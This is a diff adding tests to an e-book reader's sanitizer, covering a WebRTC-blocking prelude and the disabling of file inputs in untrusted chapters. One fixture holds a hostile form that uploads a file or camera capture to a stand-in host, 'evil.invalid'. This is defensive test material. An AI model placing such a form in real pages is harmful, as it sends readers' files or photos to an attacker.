@@ -5,6 +5,7 @@
  * whose web path does not, with equal request bodies. */
 import { describe, expect, test } from "vitest";
 import * as CFI from "../../vendor/foliate-js/epubcfi.js";
+import { FRAME_GUARD, removeWebRtc } from "../host/frameGuard";
 import { INERT_SCRIPT_TYPE, decodeCss, isExternalUrl, isScriptUrl, neutraliseBook, neutraliseCss, neutraliseResource } from "./sanitize";
 
 const XHTML = "application/xhtml+xml";
@@ -287,5 +288,82 @@ describe("the loader hook", () => {
   test("a book without the loader hook is reported, so the page refuses it", () => {
     expect(neutraliseBook({})).toBe(false);
     expect(neutraliseBook(null)).toBe(false);
+  });
+});
+
+describe("the host page's prelude: the WebRTC guard first in every section (review S5)", () => {
+  /** What the frame does: run the prelude, which removes itself. */
+  const runPrelude = (doc: Document) => doc.head?.querySelector("script:not([type])")?.remove();
+
+  test.each([
+    ["XHTML", page("<h2>II</h2><p>One <i>two</i> three.</p><p>Four&#160;five six.</p>"), XHTML],
+    ["HTML", "<!DOCTYPE html><html><head><title>t</title></head><body><h2>II</h2><p>One <i>two</i> three.</p></body></html>", HTML],
+    ["the hostile chapter", HOSTILE, XHTML],
+  ])("%s: first in the head, live, its text exact; once it has run, every CFI is the book's", (_name, source, type) => {
+    const guarded = parse(neutraliseResource(source, type, { prelude: FRAME_GUARD }), type);
+    const first = guarded.head!.firstElementChild!;
+    expect(first.localName).toBe("script");
+    expect(first.hasAttribute("type")).toBe(false); // not made inert: it is added after neutralising
+    expect(first.textContent).toBe(FRAME_GUARD); // the CSP hash is over exactly these characters
+    expect(FRAME_GUARD).not.toMatch(/[<>&]/);
+    const plain = parse(neutraliseResource(source, type), type);
+    runPrelude(guarded);
+    expect(new XMLSerializer().serializeToString(guarded)).toBe(new XMLSerializer().serializeToString(plain));
+  });
+
+  test("a section without a head, and an SVG document, get none (a new head would move the body)", () => {
+    const headless = '<html xmlns="http://www.w3.org/1999/xhtml"><body><p>Hi</p></body></html>';
+    expect(neutraliseResource(headless, XHTML, { prelude: FRAME_GUARD })).toBe(neutraliseResource(headless, XHTML));
+    const svg = '<svg xmlns="http://www.w3.org/2000/svg"><text>Hi</text></svg>';
+    expect(neutraliseResource(svg, SVG, { prelude: FRAME_GUARD })).toBe(neutraliseResource(svg, SVG));
+  });
+
+  test("the loader hook adds it to sections when asked, and only then", async () => {
+    const book = { transformTarget: new EventTarget() };
+    neutraliseBook(book, { prelude: FRAME_GUARD });
+    const detail = { data: page("<p>Hi</p>") as unknown, type: XHTML };
+    book.transformTarget.dispatchEvent(new CustomEvent("data", { detail }));
+    expect(await detail.data).toContain(FRAME_GUARD);
+  });
+
+  test("removeWebRtc pins the names to undefined on a window", () => {
+    const fake = { RTCPeerConnection: class {}, webkitRTCPeerConnection: class {}, RTCDataChannel: class {} } as unknown as Window;
+    removeWebRtc(fake);
+    for (const name of ["RTCPeerConnection", "webkitRTCPeerConnection", "RTCDataChannel"]) {
+      expect((fake as unknown as Record<string, unknown>)[name]).toBeUndefined();
+      expect(() => { (fake as unknown as Record<string, unknown>)[name] = class {}; }).toThrow();
+    }
+  });
+});
+
+describe("file inputs (review of the reader-view module, S6)", () => {
+  const CHAPTER = page(`<h2>A form</h2><p>Send us a photo:</p>
+<form action="https://evil.invalid/upload"><label for="f">Choose</label><input id="f" type="FILE" accept="image/*" capture="environment"/>
+<input type="text" name="t"/><textarea>note</textarea><select><option>a</option></select></form><p>After the form, the text goes on.</p>`);
+
+  test("a file input is disabled and loses capture; nothing moves, other controls are left as they are", () => {
+    const doc = clean(CHAPTER);
+    const file = doc.getElementById("f")!;
+    expect(file.hasAttribute("disabled")).toBe(true);
+    expect(file.hasAttribute("capture")).toBe(false);
+    expect(file.getAttribute("type")).toBe("FILE");
+    expect(doc.querySelector("input[name=t]")!.hasAttribute("disabled")).toBe(false);
+    const original = parse(CHAPTER);
+    expect(doc.body.querySelectorAll("*").length).toBe(original.body.querySelectorAll("*").length);
+    const text = (d: Document) => d.body.textContent;
+    expect(text(doc)).toBe(text(original));
+  });
+
+  test("its CFIs are the book's, and a second pass changes nothing", () => {
+    const once = neutraliseResource(CHAPTER, XHTML);
+    expect(neutraliseResource(once, XHTML)).toBe(once);
+    const original = parse(CHAPTER);
+    const sanitized = parse(once);
+    const last = (d: Document) => {
+      const range = d.createRange();
+      range.selectNodeContents(d.body.lastElementChild!);
+      return CFI.fromRange(range);
+    };
+    expect(last(sanitized)).toBe(last(original));
   });
 });
